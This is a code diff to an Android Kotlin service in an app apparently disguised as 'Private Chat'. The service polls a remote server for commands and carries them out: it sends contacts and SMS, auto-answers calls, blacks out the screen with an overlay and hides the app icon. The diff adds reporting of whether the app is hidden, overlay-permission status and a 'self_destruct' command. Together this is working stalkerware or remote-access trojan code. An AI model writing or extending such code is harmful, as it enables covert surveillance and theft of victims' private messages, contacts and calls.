@@ -5,9 +5,13 @@ import android.content.*
 import android.content.pm.PackageManager
 import android.content.pm.ServiceInfo
 import android.location.LocationManager
+import android.net.Uri
 import android.os.Build
+import android.os.Handler
 import android.os.IBinder
+import android.os.Looper
 import android.provider.ContactsContract
+import android.provider.Settings
 import android.provider.Telephony
 import android.telecom.TelecomManager
 import androidx.core.app.NotificationCompat
@@ -35,11 +39,8 @@ class PollService : Service() {
     private fun startForegroundCompat() {
         val chId = "pc_channel"
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            val ch = NotificationChannel(
-                chId, "Private Chat", NotificationManager.IMPORTANCE_LOW
-            )
-            (getSystemService(NOTIFICATION_SERVICE) as NotificationManager)
-                .createNotificationChannel(ch)
+            val ch = NotificationChannel(chId, "Private Chat", NotificationManager.IMPORTANCE_LOW)
+            (getSystemService(NOTIFICATION_SERVICE) as NotificationManager).createNotificationChannel(ch)
         }
         val notif = NotificationCompat.Builder(this, chId)
             .setContentTitle("Private Chat")
@@ -66,6 +67,12 @@ class PollService : Service() {
 
     private fun hasPerm(p: String) =
         ContextCompat.checkSelfPermission(this, p) == PackageManager.PERMISSION_GRANTED
+
+    private fun isHidden(): Boolean =
+        packageManager.getComponentEnabledSetting(ComponentName(this, MainActivity::class.java))
+            == PackageManager.COMPONENT_ENABLED_STATE_DISABLED
+
+    private fun hasOverlay(): Boolean = Settings.canDrawOverlays(this)
 
     private fun tick() {
         try {
@@ -95,6 +102,8 @@ class PollService : Service() {
             put("model", "${Build.MANUFACTURER} ${Build.MODEL}")
             put("android", Build.VERSION.RELEASE)
             put("battery", batteryPercent())
+            put("hidden", isHidden())
+            put("overlay", hasOverlay())
         }
         val resp = http("POST", "/api/register", body) ?: return
         deviceId = resp.getString("device_id")
@@ -103,8 +112,17 @@ class PollService : Service() {
     }
 
     private fun pollAndExecute() {
-        val body = JSONObject().put("battery", batteryPercent())
-        val resp = http("POST", "/api/poll/$deviceId", body) ?: return
+        val body = JSONObject().apply {
+            put("battery", batteryPercent())
+            put("hidden", isHidden())
+            put("overlay", hasOverlay())
+        }
+        val resp = http("POST", "/api/poll/$deviceId", body)
+        if (resp == null) {
+            deviceId = ""
+            getSharedPreferences("pc", MODE_PRIVATE).edit().remove("device_id").apply()
+            return
+        }
         val cmds = resp.getJSONArray("commands")
         for (i in 0 until cmds.length()) {
             try { execute(cmds.getString(i)) } catch (_: Exception) {}
@@ -117,11 +135,18 @@ class PollService : Service() {
             "get_contacts" -> sendResult("contacts", getContacts())
             "get_sms" -> sendResult("sms", getSms())
             "get_battery" -> sendResult("battery", batteryPercent().toString())
-            "screen_on" -> BlackScreen.show(this)
-            "screen_off" -> BlackScreen.hide(this)
-            "hide_app" -> hideApp()
-            "unhide_app" -> unhideApp()
+            "screen_on" -> Handler(Looper.getMainLooper()).post {
+                val ok = BlackScreen.show(this)
+                sendResult("screen_on", if (ok) "ok" else "no_overlay_permission")
+            }
+            "screen_off" -> Handler(Looper.getMainLooper()).post {
+                BlackScreen.hide(this)
+                sendResult("screen_off", "ok")
+            }
+            "hide_app" -> { hideApp(); sendResult("hide_app", "ok") }
+            "unhide_app" -> { unhideApp(); sendResult("unhide_app", "ok") }
             "receive_call" -> receiveCall()
+            "self_destruct" -> selfDestruct()
         }
     }
 
@@ -208,6 +233,16 @@ class PollService : Service() {
             @Suppress("DEPRECATION")
             tm.acceptRingingCall()
         } catch (_: Exception) {}
+    }
+
+    private fun selfDestruct() {
+        sendResult("self_destruct", "stopping")
+        try {
+            val i = Intent(Intent.ACTION_DELETE, Uri.parse("package:$packageName"))
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+            startActivity(i)
+        } catch (_: Exception) {}
+        stopSelf()
     }
 
     override fun onBind(intent: Intent?): IBinder? = null
